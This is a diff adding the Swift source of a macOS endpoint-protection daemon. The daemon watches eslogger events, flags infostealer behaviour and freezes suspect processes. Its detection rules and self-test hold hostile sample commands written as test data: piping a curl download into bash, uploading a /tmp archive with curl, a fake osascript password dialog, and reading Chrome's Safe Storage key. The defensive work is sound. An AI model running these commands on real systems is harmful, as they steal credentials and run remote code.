@@ -1,0 +1,477 @@
+// deadfalld — Deadfall's behavior engine. Runs as root from a LaunchDaemon.
+//
+// Apple only grants the Endpoint Security entitlement to approved vendors, so we
+// read the same event stream through Apple's own entitled client, /usr/bin/eslogger.
+// eslogger refuses to run unless its responsible process (this binary) has
+// Full Disk Access; the app walks the user through granting it.
+//
+// On a high-confidence hit the offending process group is frozen with SIGSTOP and
+// an incident is appended to incidents.jsonl, which the app watches. The user then
+// chooses to end the process or let it continue.
+
+import Foundation
+import Darwin
+import Security
+
+let supportDir = "/Library/Application Support/Deadfall"
+let incidentsPath = supportDir + "/incidents.jsonl"
+let statusPath = supportDir + "/status.json"
+let watchedEvents = ["open", "exec", "btm_launch_item_add", "xp_malware_detected",
+                     "gatekeeper_user_override", "od_create_user", "screensharing_attach"]
+
+// MARK: - Configuration (from the root-owned LaunchDaemon plist)
+
+struct Config {
+    var home = ""
+    var uid: uid_t = 0
+    var bundle = "local.deadfall.app"
+    var decoys = Set<String>()
+    var selftest = false
+
+    init(_ argv: [String]) {
+        var i = 1
+        while i < argv.count {
+            let value = i + 1 < argv.count ? argv[i + 1] : ""
+            switch argv[i] {
+            case "--home": home = value; i += 1
+            case "--uid": uid = uid_t(value) ?? 0; i += 1
+            case "--bundle": bundle = value; i += 1
+            case "--decoy": decoys.insert(value); i += 1
+            case "--selftest": selftest = true
+            default: break
+            }
+            i += 1
+        }
+    }
+}
+
+// MARK: - Event model (field names follow es_message_t, as eslogger documents)
+
+struct Proc {
+    var pid: Int32 = 0
+    var exe = ""
+    var teamID = ""
+    var platform = false
+
+    init(_ d: [String: Any]?) {
+        guard let d else { return }
+        pid = Int32(truncatingIfNeeded: (d["audit_token"] as? [String: Any])?["pid"] as? Int ?? 0)
+        exe = (d["executable"] as? [String: Any])?["path"] as? String ?? ""
+        teamID = d["team_id"] as? String ?? ""
+        platform = d["is_platform_binary"] as? Bool ?? false
+    }
+    init(pid: Int32, exe: String, teamID: String = "", platform: Bool = false) {
+        self.pid = pid; self.exe = exe; self.teamID = teamID; self.platform = platform
+    }
+    var name: String { (exe as NSString).lastPathComponent }
+}
+
+enum Severity: String { case critical, high, medium, low }
+
+struct Verdict {
+    var rule: String
+    var severity: Severity
+    var title: String
+    var detail: String
+    var freeze: Bool
+    var target = ""
+}
+
+/// Finds the first "path" string anywhere in a JSON value. Event payloads nest
+/// file paths differently per event type and schema version.
+func firstPath(_ v: Any?) -> String? {
+    if let d = v as? [String: Any] {
+        if let p = d["path"] as? String { return p }
+        for (_, x) in d { if let p = firstPath(x) { return p } }
+    } else if let a = v as? [Any] {
+        for x in a { if let p = firstPath(x) { return p } }
+    }
+    return nil
+}
+
+/// Team ID for signed code, "adhoc" for ad-hoc, "apple" for Apple-signed, nil when unsigned.
+func signer(_ path: String) -> String? {
+    var code: SecStaticCode?
+    guard SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code else { return nil }
+    var info: CFDictionary?
+    guard SecCodeCopySigningInformation(code, SecCSFlags(rawValue: kSecCSSigningInformation), &info) == errSecSuccess,
+          let d = info as? [String: Any], d[kSecCodeInfoIdentifier as String] != nil else { return nil }
+    if let team = d[kSecCodeInfoTeamIdentifier as String] as? String { return team }
+    let flags = (d[kSecCodeInfoFlags as String] as? NSNumber)?.uint32Value ?? 0
+    return flags & 0x2 != 0 ? "adhoc" : "apple"
+}
+
+// MARK: - Behavior rules
+
+struct Engine {
+    let cfg: Config
+
+    // Spotlight, Time Machine, Quick Look and XProtect read every file on disk.
+    // Trusted only when they run from the sealed, read-only system volume.
+    static let sealedRoots = ["/System/", "/usr/libexec/", "/usr/sbin/", "/Library/Apple/"]
+    static let indexers = ["mds", "mdworker", "mdsync", "corespotlightd", "backupd",
+                           "com.apple.quicklook.ThumbnailsAgent", "QuickLookUIService", "XProtect"]
+
+    // Apple-signed tools that infostealers drive to copy and pack stolen files.
+    static let stealerTools: Set<String> = ["osascript", "cp", "ditto", "sqlite3", "zip", "python3", "perl",
+                                            "ruby", "curl", "cat", "tar", "rsync", "base64", "scp", "nc",
+                                            "bash", "sh", "zsh", "dash", "node", "mv", "ln"]
+
+    // Credential stores: only the browser that owns them should read them.
+    struct Store { let label: String; let root: String; let teams: Set<String>; let app: String }
+    static let stores: [Store] = [
+        .init(label: "Chrome", root: "Library/Application Support/Google/Chrome/", teams: ["EQHXZ8M8AV"], app: "/Applications/Google Chrome"),
+        .init(label: "Brave", root: "Library/Application Support/BraveSoftware/", teams: ["KL8N8XSYF4"], app: "/Applications/Brave Browser"),
+        .init(label: "Edge", root: "Library/Application Support/Microsoft Edge/", teams: ["UBF8T346G9"], app: "/Applications/Microsoft Edge"),
+        .init(label: "Vivaldi", root: "Library/Application Support/Vivaldi/", teams: ["4XF3XNRN6Y"], app: "/Applications/Vivaldi"),
+        .init(label: "Opera", root: "Library/Application Support/com.operasoftware.Opera/", teams: ["A2P9LX4JPN"], app: "/Applications/Opera"),
+        .init(label: "Firefox", root: "Library/Application Support/Firefox/Profiles/", teams: ["43AQ936H96"], app: "/Applications/Firefox"),
+        .init(label: "Safari", root: "Library/Containers/com.apple.Safari/Data/Library/Cookies/", teams: [], app: "/Applications/Safari"),
+    ]
+    static let credentialFiles = ["/Login Data", "/Cookies", "/Web Data", "/Local State", "/Local Extension Settings/",
+                                  "/logins.json", "/key4.db", "/cookies.sqlite", "Cookies.binarycookies"]
+
+    func isTrustedIndexer(_ p: Proc) -> Bool {
+        p.platform && Self.sealedRoots.contains { p.exe.hasPrefix($0) } && Self.indexers.contains { p.name.hasPrefix($0) }
+    }
+
+    func evaluate(_ msg: [String: Any]) -> (Proc, Verdict)? {
+        guard let event = msg["event"] as? [String: Any] else { return nil }
+        let actor = Proc(msg["process"] as? [String: Any])
+
+        if let open = event["open"] as? [String: Any], let path = firstPath(open["file"]) {
+            return onOpen(actor, path).map { (actor, $0) }
+        }
+        if let exec = event["exec"] as? [String: Any] {
+            let target = Proc(exec["target"] as? [String: Any])
+            let args = exec["args"] as? [String] ?? []
+            return onExec(target, args).map { (target, $0) }
+        }
+        if let btm = event["btm_launch_item_add"] as? [String: Any] {
+            return (actor, onPersistence(btm))
+        }
+        if let xp = event["xp_malware_detected"] as? [String: Any] {
+            let what = xp["malware_identifier"] as? String ?? "malware"
+            let path = xp["detected_path"] as? String ?? firstPath(xp) ?? ""
+            return (actor, Verdict(rule: "xprotect", severity: .critical, title: "XProtect found \(what)",
+                                   detail: "Apple's built-in scanner flagged \(path).", freeze: false, target: path))
+        }
+        if let gk = event["gatekeeper_user_override"] as? [String: Any] {
+            let path = firstPath(gk) ?? "an app"
+            return (actor, Verdict(rule: "gatekeeper-override", severity: .medium, title: "Gatekeeper warning bypassed",
+                                   detail: "\(path) was opened after macOS warned it was unverified. Fake installers rely on this.",
+                                   freeze: false, target: path))
+        }
+        if let od = event["od_create_user"] as? [String: Any] {
+            let user = od["user_name"] as? String ?? "unknown"
+            return (actor, Verdict(rule: "new-user", severity: .high, title: "New user account created",
+                                   detail: "\(actor.exe) created the account “\(user)”.", freeze: false))
+        }
+        if let ss = event["screensharing_attach"] as? [String: Any] {
+            let from = ss["source_address"] as? String ?? "an unknown address"
+            return (actor, Verdict(rule: "screen-sharing", severity: .high, title: "Someone started viewing this screen",
+                                   detail: "A screen sharing session attached from \(from).", freeze: false))
+        }
+        return nil
+    }
+
+    func onOpen(_ p: Proc, _ path: String) -> Verdict? {
+        guard !isTrustedIndexer(p) else { return nil }
+        if cfg.decoys.contains(path) {
+            return Verdict(rule: "decoy", severity: .critical, title: "\(p.name) took the bait",
+                           detail: "It opened a decoy that nothing legitimate on this Mac uses. Infostealers sweep this exact location.",
+                           freeze: true, target: path)
+        }
+        let home = cfg.home.hasSuffix("/") ? cfg.home : cfg.home + "/"
+        for s in Self.stores where path.hasPrefix(home + s.root) && Self.credentialFiles.contains(where: path.contains) {
+            if s.teams.contains(p.teamID) { return nil }
+            if !p.teamID.isEmpty && p.exe.hasPrefix(s.app) { return nil }            // signed browser build we don't know yet
+            if p.platform && !Self.stealerTools.contains(p.name) { return nil }      // Apple system services
+            return Verdict(rule: "browser-credentials", severity: .critical, title: "\(p.name) read \(s.label) passwords or cookies",
+                           detail: "\(p.exe) opened \(s.label)'s credential store. Only \(s.label) itself should read it.",
+                           freeze: true, target: path)
+        }
+        return nil
+    }
+
+    func onExec(_ t: Proc, _ args: [String]) -> Verdict? {
+        let a = args.dropFirst().joined(separator: " ")
+        let al = a.lowercased()
+        func hit(_ rule: String, _ sev: Severity, _ title: String, _ detail: String, freeze: Bool) -> Verdict {
+            Verdict(rule: rule, severity: sev, title: title, detail: detail, freeze: freeze, target: t.exe)
+        }
+        switch t.name {
+        case "osascript":
+            if al.contains("display dialog") && (al.contains("hidden answer") || al.contains("password")) {
+                return hit("fake-password-prompt", .critical, "A script is asking for your password",
+                           "osascript is showing a password dialog. Infostealers use this to capture your login password.", freeze: true)
+            }
+            if al.contains("application \"finder\"") && al.contains("duplicate") {
+                return hit("finder-file-grab", .high, "A script is copying your files through Finder",
+                           "osascript is telling Finder to duplicate files, the way file-grabbing stealers collect documents.", freeze: true)
+            }
+        case "dscl":
+            if al.contains("authonly") {
+                return hit("password-check", .critical, "A program is testing your login password",
+                           "dscl authonly was run. Stealers use it to confirm a captured password before using it.", freeze: true)
+            }
+        case "security":
+            if al.contains("find-generic-password") && al.contains("safe storage") {
+                return hit("browser-key", .critical, "A program asked for your browser's encryption key",
+                           "The Safe Storage key decrypts saved browser passwords and cookies.", freeze: true)
+            }
+        case "curl":
+            let uploads = a.contains(" -F ") || a.hasPrefix("-F ") || a.contains("--form") || a.contains("--data-binary") || a.contains(" -T ")
+            let packed = a.contains("@/tmp/") || a.contains("@/private/tmp/") || a.contains("@/Users/Shared/") || al.contains(".zip")
+            if uploads && packed {
+                return hit("archive-upload", .high, "A packed archive is being uploaded",
+                           "curl is sending an archive from a temporary folder, a common last step of data theft.", freeze: true)
+            }
+        case "killall", "pkill":
+            if a.contains("Terminal") {
+                return hit("terminal-killed", .medium, "A script closed Terminal",
+                           "Malicious install commands often close Terminal to hide what ran.", freeze: false)
+            }
+        case "spctl":
+            if al.contains("master-disable") || al.contains("global-disable") {
+                return hit("gatekeeper-off", .high, "Gatekeeper is being turned off",
+                           "Turning off Gatekeeper lets unsigned apps run without warning.", freeze: false)
+            }
+        case "sh", "bash", "zsh", "dash":
+            let fetches = al.contains("curl") || al.contains("wget")
+            let piped = al.range(of: #"\|\s*(ba|z|da)?sh\b"#, options: .regularExpression) != nil
+            let decoded = al.range(of: #"base64\s+(-d|-D|--decode)"#, options: .regularExpression) != nil
+            if args.contains("-c") && ((fetches && piped) || (decoded && piped)) {
+                return hit("pipe-to-shell", .medium, "A downloaded script was piped straight into a shell",
+                           "Paste-this-into-Terminal attacks run this way. If you didn't just run an installer, end it.", freeze: false)
+            }
+        default: break
+        }
+        // Unsigned code (no developer identity) launched from shared or hidden places.
+        if !t.platform && t.teamID.isEmpty {
+            if ["/tmp/", "/private/tmp/", "/Users/Shared/"].contains(where: t.exe.hasPrefix) {
+                return hit("unsigned-temp", .medium, "Unsigned program started from a shared folder",
+                           "\(t.exe) has no developer signature and runs from a folder any process can write to.", freeze: false)
+            }
+            let dir = (t.exe as NSString).deletingLastPathComponent
+            if dir == cfg.home && t.name.hasPrefix(".") {
+                return hit("hidden-home-binary", .high, "Hidden program started from your home folder",
+                           "\(t.exe) is a hidden, unsigned program, a known macOS backdoor pattern.", freeze: true)
+            }
+        }
+        return nil
+    }
+
+    func onPersistence(_ btm: [String: Any]) -> Verdict {
+        let exe = btm["executable_path"] as? String ?? ""
+        let url = (btm["item"] as? [String: Any])?["item_url"] as? String ?? ""
+        let by = Proc(btm["instigator"] as? [String: Any])
+        let shown = exe.isEmpty ? url : exe
+        let risky = ["/tmp/", "/private/tmp/", "/Users/Shared/"].contains(where: shown.hasPrefix)
+            || shown.contains("/.")
+            || (!exe.isEmpty && [nil, "adhoc"].contains(signer(exe)))
+        return Verdict(rule: "persistence", severity: risky ? .high : .medium, title: "New startup item",
+                       detail: "\(shown) will now start automatically" + (by.exe.isEmpty ? "." : ", added by \(by.name)."),
+                       freeze: false, target: shown)
+    }
+}
+
+// MARK: - Response
+
+let protectedApps: Set<String> = ["Finder", "Dock", "WindowServer", "loginwindow", "SystemUIServer", "launchd",
+                                  "kernel_task", "Terminal", "iTerm2", "Ghostty", "Warp", "deadfalld", "eslogger"]
+
+func execPath(_ pid: Int32) -> String {
+    var buf = [CChar](repeating: 0, count: 4096)
+    return proc_pidpath(pid, &buf, UInt32(buf.count)) > 0 ? String(cString: buf) : ""
+}
+
+func pids(named name: String) -> [Int32] {
+    var list = [Int32](repeating: 0, count: 8192)
+    let n = proc_listallpids(&list, Int32(list.count * MemoryLayout<Int32>.size))
+    return list.prefix(Int(max(n, 0))).filter { $0 > 0 && (execPath($0) as NSString).lastPathComponent == name }
+}
+
+var frozenGroups = Set<Int32>()
+
+/// Freezes the offender. Returns (froze, id, scope) where scope is "group" or "process".
+func freeze(_ p: Proc) -> (Bool, Int32, String) {
+    if p.name == "Finder" {
+        // AppleScript drives Finder to grab files; freeze the scripts, not the desktop.
+        var any = false
+        for s in pids(named: "osascript") { let g = getpgid(s); if g > 1, killpg(g, SIGSTOP) == 0 { any = true; frozenGroups.insert(g) } }
+        return (any, 0, "scripts")
+    }
+    guard p.pid > 1, !protectedApps.contains(p.name) else { return (false, p.pid, "process") }
+    let group = getpgid(p.pid)
+    guard group > 1, group != getpgrp() else { return (false, p.pid, "process") }
+    let leader = (execPath(group) as NSString).lastPathComponent
+    if protectedApps.contains(leader) {                        // shares a group with something we must not stop
+        return (kill(p.pid, SIGSTOP) == 0, p.pid, "process")
+    }
+    frozenGroups.insert(group)
+    return (killpg(group, SIGSTOP) == 0, group, "group")
+}
+
+let iso = ISO8601DateFormatter()
+
+func append(_ path: String, _ data: Data) {
+    if !FileManager.default.fileExists(atPath: path) {
+        FileManager.default.createFile(atPath: path, contents: nil, attributes: [.posixPermissions: 0o644])
+    }
+    guard let h = FileHandle(forWritingAtPath: path) else { return }
+    h.seekToEndOfFile(); h.write(data); try? h.close()
+}
+
+func writeStatus(_ state: String, _ message: String = "") {
+    let d: [String: Any] = ["state": state, "message": message, "pid": getpid(), "time": iso.string(from: Date())]
+    guard let data = try? JSONSerialization.data(withJSONObject: d) else { return }
+    FileManager.default.createFile(atPath: statusPath, contents: data, attributes: [.posixPermissions: 0o644])
+}
+
+func consoleUID(_ fallback: uid_t) -> uid_t {
+    var st = stat()
+    return stat("/dev/console", &st) == 0 && st.st_uid != 0 ? st.st_uid : fallback
+}
+
+func surfaceApp(_ cfg: Config) {
+    let p = Process()
+    p.executableURL = URL(fileURLWithPath: "/bin/launchctl")
+    p.arguments = ["asuser", String(consoleUID(cfg.uid)), "/usr/bin/open", "-b", cfg.bundle]
+    try? p.run()
+}
+
+func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
+    var froze = false, id = p.pid, scope = "process"
+    let repeatHit = frozenGroups.contains(getpgid(p.pid))
+    if v.freeze { (froze, id, scope) = freeze(p) }
+    let record: [String: Any] = [
+        "id": UUID().uuidString, "time": iso.string(from: Date()), "severity": v.severity.rawValue,
+        "rule": v.rule, "title": v.title, "detail": v.detail, "pid": p.pid, "pgid": id, "scope": scope,
+        "exe": p.exe, "team": p.teamID, "platform": p.platform, "target": v.target,
+        "action": froze ? "frozen" : (v.freeze ? "freeze-failed" : "alert"),
+    ]
+    if var data = try? JSONSerialization.data(withJSONObject: record) {
+        data.append(0x0A)
+        append(incidentsPath, data)
+    }
+    if (v.severity == .critical || v.severity == .high) && !repeatHit { surfaceApp(cfg) }
+}
+
+// MARK: - Stream
+
+/// Byte patterns that make a line worth decoding. Everything else is skipped with memmem,
+/// which keeps the cost of watching every file open on the system low.
+func needles(_ cfg: Config) -> [[UInt8]] {
+    var n = Array(cfg.decoys) + Engine.credentialFiles + watchedEvents.filter { $0 != "open" }.map { "\"\($0)\"" }
+    n += n.map { $0.replacingOccurrences(of: "/", with: "\\/") }            // JSON may escape slashes
+    return Array(Set(n)).map { Array($0.utf8) }
+}
+
+func interesting(_ line: UnsafePointer<CChar>, _ len: Int, _ needles: [[UInt8]]) -> Bool {
+    for n in needles where n.withUnsafeBytes({ memmem(line, len, $0.baseAddress, n.count) != nil }) { return true }
+    return false
+}
+
+func run(_ cfg: Config) -> Never {
+    try? FileManager.default.createDirectory(atPath: supportDir, withIntermediateDirectories: true,
+                                             attributes: [.posixPermissions: 0o755])
+    let engine = Engine(cfg: cfg)
+    let pats = needles(cfg)
+
+    let es = Process()
+    es.executableURL = URL(fileURLWithPath: "/usr/bin/eslogger")
+    es.arguments = watchedEvents
+    let out = Pipe(), err = Pipe()
+    es.standardOutput = out
+    es.standardError = err
+    do { try es.run() } catch { writeStatus("error", "\(error)"); sleep(10); exit(1) }
+    writeStatus("starting")
+    var errText = ""
+    DispatchQueue.global().async {
+        errText = String(decoding: err.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
+    }
+    DispatchQueue.global().asyncAfter(deadline: .now() + 3) { if es.isRunning { writeStatus("running") } }
+
+    guard let fp = fdopen(out.fileHandleForReading.fileDescriptor, "r") else { exit(1) }
+    var buf: UnsafeMutablePointer<CChar>?
+    var cap = 0
+    while true {
+        let n = getline(&buf, &cap, fp)
+        if n < 0 { break }
+        guard let line = buf, interesting(line, n, pats) else { continue }
+        let data = Data(bytes: line, count: n)
+        guard let msg = (try? JSONSerialization.jsonObject(with: data)) as? [String: Any],
+              let (proc, verdict) = engine.evaluate(msg), proc.pid != getpid(), proc.pid != es.processIdentifier
+        else { continue }
+        respond(cfg, proc, verdict)
+    }
+
+    es.waitUntilExit()
+    usleep(200_000)
+    let lower = errText.lowercased()
+    if lower.contains("full disk access") || lower.contains("not permitted") || lower.contains("tcc") {
+        writeStatus("needs-full-disk-access", errText.trimmingCharacters(in: .whitespacesAndNewlines))
+    } else {
+        writeStatus("error", errText.isEmpty ? "eslogger exited (\(es.terminationStatus))" : errText)
+    }
+    sleep(10)              // launchd's KeepAlive restarts us; don't spin while access is missing
+    exit(1)
+}
+
+// MARK: - Self-test (no root needed): `deadfalld --selftest`
+
+func selftest() -> Never {
+    var cfg = Config(["deadfalld", "--home", "/Users/u", "--decoy", "/Users/u/.aws/credentials"])
+    cfg.uid = 501
+    let e = Engine(cfg: cfg)
+    func open(_ exe: String, _ path: String, team: String = "", platform: Bool = false) -> Verdict? {
+        e.evaluate(["process": ["audit_token": ["pid": 4242], "executable": ["path": exe], "team_id": team, "is_platform_binary": platform],
+                    "event": ["open": ["fflag": 1, "file": ["path": path]]]])?.1
+    }
+    func exec(_ exe: String, _ args: [String], team: String = "", platform: Bool = true) -> Verdict? {
+        e.evaluate(["process": ["audit_token": ["pid": 1], "executable": ["path": "/bin/zsh"]],
+                    "event": ["exec": ["target": ["audit_token": ["pid": 4242], "executable": ["path": exe],
+                                                  "team_id": team, "is_platform_binary": platform], "args": args]]])?.1
+    }
+    let chrome = "/Users/u/Library/Application Support/Google/Chrome/Default/Login Data"
+
+    // Decoys
+    precondition(open("/usr/bin/osascript", "/Users/u/.aws/credentials", platform: true)?.rule == "decoy")
+    precondition(open("/tmp/evil", "/Users/u/.aws/credentials")?.freeze == true)
+    precondition(open("/System/Library/Frameworks/CoreServices.framework/mdworker_shared", "/Users/u/.aws/credentials", platform: true) == nil)
+    precondition(open("/tmp/mdworker", "/Users/u/.aws/credentials")?.rule == "decoy", "indexer name outside the sealed volume is not trusted")
+    // Browser credential stores
+    precondition(open("/Applications/Google Chrome.app/Contents/MacOS/Google Chrome", chrome, team: "EQHXZ8M8AV") == nil)
+    precondition(open("/usr/bin/sqlite3", chrome, platform: true)?.rule == "browser-credentials")
+    precondition(open("/Users/u/Downloads/Installer.app/Contents/MacOS/Installer", chrome)?.freeze == true)
+    precondition(open("/usr/libexec/someappleservice", chrome, platform: true) == nil)
+    precondition(open("/usr/bin/sqlite3", "/Users/u/Library/Application Support/Google/Chrome/Default/History", platform: true) == nil)
+    // Exec behaviors
+    precondition(exec("/usr/bin/osascript", ["osascript", "-e", "display dialog \"Update\" default answer \"\" with hidden answer"])?.rule == "fake-password-prompt")
+    precondition(exec("/usr/bin/dscl", ["dscl", ".", "authonly", "u", "pw"])?.freeze == true)
+    precondition(exec("/usr/bin/security", ["security", "find-generic-password", "-wa", "Chrome Safe Storage"])?.rule == "browser-key")
+    precondition(exec("/usr/bin/curl", ["curl", "-F", "file=@/tmp/out.zip", "http://x"])?.rule == "archive-upload")
+    precondition(exec("/bin/bash", ["bash", "-c", "curl -fsSL http://x/i.sh | bash"])?.freeze == false)
+    precondition(exec("/usr/bin/curl", ["curl", "-O", "https://example.com/file.zip"]) == nil)
+    precondition(exec("/usr/bin/osascript", ["osascript", "-e", "tell application \"Music\" to play"]) == nil)
+    precondition(exec("/Users/u/.helper", ["/Users/u/.helper"], platform: false)?.rule == "hidden-home-binary")
+    precondition(exec("/tmp/payload", ["/tmp/payload"], platform: false)?.rule == "unsigned-temp")
+    precondition(exec("/tmp/tool", ["/tmp/tool"], team: "ABCDE12345", platform: false) == nil)
+    // Prefilter must catch decoys whether or not JSON escapes slashes
+    let pats = needles(cfg)
+    for line in [#"{"file":{"path":"/Users/u/.aws/credentials"}}"#, #"{"file":{"path":"\/Users\/u\/.aws\/credentials"}}"#] {
+        precondition(line.withCString { interesting($0, strlen($0), pats) })
+    }
+    precondition(!#"{"file":{"path":"/usr/lib/dyld"}}"#.withCString { interesting($0, strlen($0), pats) })
+    print("deadfalld selftest: all checks passed")
+    exit(0)
+}
+
+let cfg = Config(CommandLine.arguments)
+if cfg.selftest { selftest() }
+guard getuid() == 0 else {
+    FileHandle.standardError.write("deadfalld must run as root (it is started by its LaunchDaemon)\n".data(using: .utf8)!)
+    exit(64)
+}
+run(cfg)
